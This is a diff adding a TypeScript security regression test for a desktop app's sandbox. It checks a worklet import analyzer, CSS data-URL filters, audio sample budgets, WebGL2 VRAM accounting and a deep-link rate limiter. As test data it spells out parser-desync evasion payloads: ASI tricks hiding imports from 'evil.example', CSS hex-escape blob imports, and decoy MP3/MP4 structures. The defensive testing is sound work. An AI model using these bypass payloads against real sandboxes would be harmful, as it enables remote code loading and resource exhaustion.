@@ -21,6 +21,7 @@ import {
   classifyDesktopHttpsRequest,
   computeInlineAttachmentBytes,
   createBridgeBodyBudget,
+  createDeepLinkRateLimiter,
   createPinnedHttpsBudget,
   extractBundledCliArgs,
   fetchPinnedPublicHttps,
@@ -7710,4 +7711,229 @@ test("sandbox guards block CSSStyleProperties shadowing, Blob/Path2D newTarget T
   const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
   assert.equal(run.status, 0, `sandbox guard subprocess failed:\n${run.stderr}`);
   assert.match(run.stdout, /SANDBOX_PASS_ALL_OK/);
+});
+
+test("worklet analyzer blocks arrow-block ASI desync across (, [, template, and +/-; CSS hex-escape newline desync; MP3/ADTS decoy chains; MP4 <1000 Hz stsd; WebGL2 default/active TransformFeedback; and deep-link rate limiter", () => {
+  // 1. Worklet analyzer ASI desync across `(`, `[`, template literals, and unary `+`/`-` after arrow blocks.
+  const analyze = createWorkletModuleAnalyzer();
+  const arrowAsiPayloads = [
+    `let a = () => {}\n(1), y\n/ 2; import "https://evil.example/paren.js" // 1`,
+    `let a = () => {}\n[0], y\n/ 2; import "https://evil.example/bracket.js" // 1`,
+    "let a = () => {}\n`x`, y\n/ 2; import \"https://evil.example/tpl.js\" // 1",
+    `let a = () => {}\n+1, y\n/ 2; import "https://evil.example/plus.js" // 1`,
+    `let a = () => {}\n-1, y\n/ 2; import "https://evil.example/minus.js" // 1`,
+  ];
+  for (const src of arrowAsiPayloads) {
+    let caught = false;
+    try {
+      const res = analyze(src);
+      assert.ok(
+        res.specifiers.some((s) => s.value.startsWith("https://evil.example/")),
+        `worklet analyzer must detect static import hidden after arrow-block ASI: ${src}`,
+      );
+      caught = true;
+    } catch (err) {
+      assert.match((err as Error).message, /ambiguous|import|worklet/i);
+      caught = true;
+    }
+    assert.equal(caught, true);
+  }
+  const arrowAsiDynamic = `let a = () => {}\n(1), y\n/ 2; import("https://evil.example/dyn.js") // 1`;
+  assert.throws(() => analyze(arrowAsiDynamic), /dynamic import|ambiguous/i);
+
+  // 2. CSS Syntax Level 3 hex-escape + newline desync in stripCssComments() / extractCssDataUrls().
+  const hexNewlineBlobCss = `@import "\\61\n/*";\n@import "blob:https://example.com/00000000-0000-0000-0000-000000000000";`;
+  assert.throws(() => assertSafeCssDataImages(hexNewlineBlobCss, "test"), /@import.*blob:/i);
+  const hexCrLfBlobCss = `@import "\\61\r\n/*";\n@import "blob:https://example.com/11111111-1111-1111-1111-111111111111";`;
+  assert.throws(() => assertSafeCssDataImages(hexCrLfBlobCss, "test"), /@import.*blob:/i);
+  const hexNewlineDataUrlCss = `.a { content: "\\61\n/*"; background: url("data:image/svg+xml,<svg><image href='data:image/png;base64,AA=='/></svg>"); }`;
+  assert.throws(() => assertSafeCssDataImages(hexNewlineDataUrlCss, "test"), /SVG|data:/i);
+
+  // 3. Pre-decode MP3/ADTS decoy headers hiding a contiguous 8 kHz MPEG-2.5 Layer 3 chain.
+  {
+    const frame8k = new Uint8Array(72);
+    // MPEG-2.5 Layer 3, 8 kbps, 8000 Hz, stereo -> 576 samples/frame * 2 ch * 6 (48k/8k) = 6912 samples per 72 B
+    frame8k.set([0xff, 0xe3, 0x18, 0x00], 0);
+    // Build a 1.02 MB buffer with contiguous 8 kHz frames starting at offset 4, overlaid with non-chaining
+    // 320 kbps 44.1 kHz decoy headers (frameSize = 1044) separated by 1-byte gaps.
+    const decoyBuf = new Uint8Array(4 + 72 * 5000);
+    for (let p = 4; p + 72 <= decoyBuf.length; p += 72) decoyBuf.set(frame8k, p);
+    for (let d = 0; d + 1045 <= decoyBuf.length - 72 * 20; d += 1045) {
+      decoyBuf.set([0xff, 0xfb, 0xe0, 0x00], d); // 320 kbps 44.1 kHz decoy (does not chain to d+1044)
+    }
+    const est = estimateEncodedAudioSamples(decoyBuf, 10_000_000, 48_000);
+    assert.equal(est.ok, false, "MP3 decoy headers hiding a contiguous 8 kHz stream must not pass budget");
+
+    // Same-codec competing chain embedded inside chained 320 kbps frames must also fail closed.
+    const chainedPoly = new Uint8Array(1044 * 3);
+    chainedPoly.set([0xff, 0xfb, 0xe0, 0x00], 0);
+    chainedPoly.set([0xff, 0xfb, 0xe0, 0x00], 1044);
+    chainedPoly.set([0xff, 0xfb, 0xe0, 0x00], 2088);
+    for (let k = 0; k < 6; k++) chainedPoly.set(frame8k, 8 + k * 72);
+    assert.equal(
+      estimateEncodedAudioSamples(chainedPoly, MAX_UNTRUSTED_AUDIO_SAMPLES, 48_000).ok,
+      false,
+      "chained MP3 hiding a competing same-codec 8 kHz chain must fail closed",
+    );
+  }
+
+  // 4. MP4 stsd sample rate < 1000 Hz (v0 and QuickTime v2) must fail closed instead of falling back to mdhdTimescale.
+  {
+    const box = (type: string, body: Uint8Array): Uint8Array => {
+      const out = new Uint8Array(8 + body.length);
+      const dv = new DataView(out.buffer);
+      dv.setUint32(0, out.length, false);
+      for (let i = 0; i < 4; i++) out[4 + i] = type.charCodeAt(i);
+      out.set(body, 8);
+      return out;
+    };
+    const concat = (...parts: Uint8Array[]): Uint8Array => {
+      const out = new Uint8Array(parts.reduce((s, p) => s + p.length, 0));
+      let off = 0;
+      for (const p of parts) { out.set(p, off); off += p.length; }
+      return out;
+    };
+    const makeLowSrMp4 = (qtVer: 0 | 2, lowSr: number): Uint8Array => {
+      const ftyp = box("ftyp", new Uint8Array([0x69, 0x73, 0x6f, 0x6d, 0, 0, 0, 0]));
+      const mvhdBody = new Uint8Array(20);
+      new DataView(mvhdBody.buffer).setUint32(12, 48000, false);
+      new DataView(mvhdBody.buffer).setUint32(16, 48000, false);
+      const mdhdBody = new Uint8Array(20);
+      new DataView(mdhdBody.buffer).setUint32(12, 48000, false);
+      new DataView(mdhdBody.buffer).setUint32(16, 48000, false);
+      const hdlrBody = new Uint8Array(12);
+      hdlrBody.set([0x73, 0x6f, 0x75, 0x6e], 8); // soun
+      const entryLen = qtVer === 2 ? 72 : 36;
+      const entry = new Uint8Array(entryLen);
+      const edv = new DataView(entry.buffer);
+      edv.setUint32(0, entryLen, false);
+      entry.set([0x72, 0x61, 0x77, 0x20], 4); // "raw "
+      edv.setUint16(16, qtVer, false);
+      edv.setUint16(24, 1, false);
+      edv.setUint16(32, qtVer === 2 ? 48000 : lowSr, false);
+      if (qtVer === 2) {
+        edv.setFloat64(36, lowSr, false);
+        edv.setUint32(44, 1, false);
+      }
+      const stsdHead = new Uint8Array(8);
+      new DataView(stsdHead.buffer).setUint32(4, 1, false);
+      const stszBody = new Uint8Array(12);
+      new DataView(stszBody.buffer).setUint32(4, 1, false);
+      new DataView(stszBody.buffer).setUint32(8, 200_000, false);
+      const stbl = box("stbl", concat(box("stsd", concat(stsdHead, entry)), box("stsz", stszBody)));
+      const trak = box("trak", concat(box("mdhd", mdhdBody), box("hdlr", hdlrBody), stbl));
+      return concat(ftyp, box("moov", concat(box("mvhd", mvhdBody), trak)));
+    };
+    assert.equal(estimateEncodedAudioSamples(makeLowSrMp4(0, 100), MAX_UNTRUSTED_AUDIO_SAMPLES, 48_000).ok, false, "MP4 v0 stsd sample rate 100 Hz must fail closed");
+    assert.equal(estimateEncodedAudioSamples(makeLowSrMp4(2, 100), MAX_UNTRUSTED_AUDIO_SAMPLES, 48_000).ok, false, "MP4 v2 stsd sample rate 100 Hz must fail closed");
+  }
+
+  // 5. WebGL2 default TransformFeedback (null) and active/paused TransformFeedback retain deleted buffer VRAM.
+  {
+    const graphicsUrl = pathToFileURL(resolve("shared/graphics-budget.ts")).href;
+    const tfScript = `
+      import assert from "node:assert/strict";
+      const TRANSFORM_FEEDBACK_BUFFER = 0x8c8e;
+      const TRANSFORM_FEEDBACK_BINDING = 0x8e25;
+      const TRANSFORM_FEEDBACK_ACTIVE = 0x8e24;
+      const TRANSFORM_FEEDBACK_BUFFER_BINDING = 0x8c8f;
+      const MAX_TF_ATTRIBS = 0x8c8b;
+      const BUFFER_SIZE = 0x8764;
+      class FakeWebGL2 {
+        constructor() {
+          this._bufBound = new Map();
+          this._tfBound = null;
+          this._defaultTfSlots = new Map();
+          this._tfSlots = new Map();
+          this._tfActive = false;
+          this._bufSize = new WeakMap();
+        }
+        createBuffer() { return {}; }
+        createTransformFeedback() { const tf = {}; this._tfSlots.set(tf, new Map()); return tf; }
+        bindBuffer(t, b) { this._bufBound.set(t, b); }
+        bindTransformFeedback(_t, tf) { this._tfBound = tf; }
+        bindBufferBase(t, idx, b) {
+          this._bufBound.set(t, b);
+          if (t === TRANSFORM_FEEDBACK_BUFFER) {
+            const slots = this._tfBound ? this._tfSlots.get(this._tfBound) : this._defaultTfSlots;
+            slots.set(idx, b);
+          }
+        }
+        bufferData(t, size) {
+          const b = this._bufBound.get(t);
+          if (b) this._bufSize.set(b, typeof size === "number" ? size : size.byteLength);
+        }
+        beginTransformFeedback() { this._tfActive = true; }
+        pauseTransformFeedback() { /* remains active while paused */ }
+        endTransformFeedback() { this._tfActive = false; }
+        deleteBuffer(_b) {}
+        deleteTransformFeedback(_tf) {}
+        isTransformFeedback() { return this._tfActive; }
+        getParameter(p) {
+          if (p === 0x8894) return this._bufBound.get(0x8892) ?? null;
+          if (p === TRANSFORM_FEEDBACK_BINDING) return this._tfBound;
+          if (p === TRANSFORM_FEEDBACK_ACTIVE) return this._tfActive;
+          if (p === MAX_TF_ATTRIBS) return 4;
+          return null;
+        }
+        getIndexedParameter(p, idx) {
+          if (p === TRANSFORM_FEEDBACK_BUFFER_BINDING) {
+            const slots = this._tfBound ? this._tfSlots.get(this._tfBound) : this._defaultTfSlots;
+            return slots.get(idx) ?? null;
+          }
+          return null;
+        }
+        getBufferParameter(t, p) {
+          if (p === BUFFER_SIZE) {
+            const b = this._bufBound.get(t);
+            return b ? (this._bufSize.get(b) ?? 0) : 0;
+          }
+          return 0;
+        }
+      }
+      globalThis.WebGL2RenderingContext = FakeWebGL2;
+      const { installGraphicsAllocationGuards } = await import(${JSON.stringify(graphicsUrl)});
+      const { webgl } = installGraphicsAllocationGuards({ maxLiveWebglBytes: 64 * 1024 * 1024 });
+      const gl = new FakeWebGL2();
+
+      // Case A: default TF (null) retains deleted buffer after switching to custom TF.
+      const b1 = gl.createBuffer();
+      gl.bindBuffer(0x8892, b1);
+      gl.bufferData(0x8892, 32 * 1024 * 1024, 0x88e4);
+      gl.bindBufferBase(TRANSFORM_FEEDBACK_BUFFER, 0, b1);
+      const tf1 = gl.createTransformFeedback();
+      gl.bindTransformFeedback(0x8e22, tf1);
+      gl.deleteBuffer(b1);
+      assert.equal(webgl.liveBytes(), 32 * 1024 * 1024, "default TransformFeedback must retain deleted buffer VRAM");
+
+      // Case B: active/paused custom TF retains deleted buffer VRAM.
+      const b2 = gl.createBuffer();
+      gl.bindBuffer(0x8892, b2);
+      gl.bufferData(0x8892, 32 * 1024 * 1024, 0x88e4);
+      gl.bindBufferBase(TRANSFORM_FEEDBACK_BUFFER, 0, b2);
+      gl.beginTransformFeedback(0);
+      gl.pauseTransformFeedback();
+      gl.deleteBuffer(b2);
+      assert.equal(webgl.liveBytes(), 64 * 1024 * 1024, "active/paused TransformFeedback must retain deleted buffer VRAM");
+      // Trying to allocate a 3rd 32 MiB buffer must now fail the 64 MiB VRAM cap!
+      const b3 = gl.createBuffer();
+      gl.bindBuffer(0x8892, b3);
+      assert.throws(() => gl.bufferData(0x8892, 32 * 1024 * 1024, 0x88e4), /WebGL|budget|exceed/i);
+      console.log("WEBGL_TF_OK");
+    `;
+    const tfRun = spawnSync(process.execPath, ["--input-type=module", "-e", tfScript], { encoding: "utf8", timeout: 15000 });
+    assert.equal(tfRun.status, 0, `WebGL2 TF test failed:\n${tfRun.stderr}`);
+    assert.match(tfRun.stdout, /WEBGL_TF_OK/);
+  }
+
+  // 6. Deep-link rate limiter blocks rapid focus/consent storms while allowing spaced requests.
+  {
+    const rl = createDeepLinkRateLimiter({ minIntervalMs: 2000, maxPerMinute: 3 });
+    assert.equal(rl.allow(10_000), true);
+    assert.equal(rl.allow(10_500), false, "rapid second deep link within minIntervalMs must be dropped");
+    assert.equal(rl.allow(12_000), true);
+    assert.equal(rl.allow(14_000), true);
+    assert.equal(rl.allow(16_000), false, "4th deep link within 60s window must be dropped");
+    assert.equal(rl.allow(70_001), true, "deep link after 60s window expires must be allowed");
+  }
 });
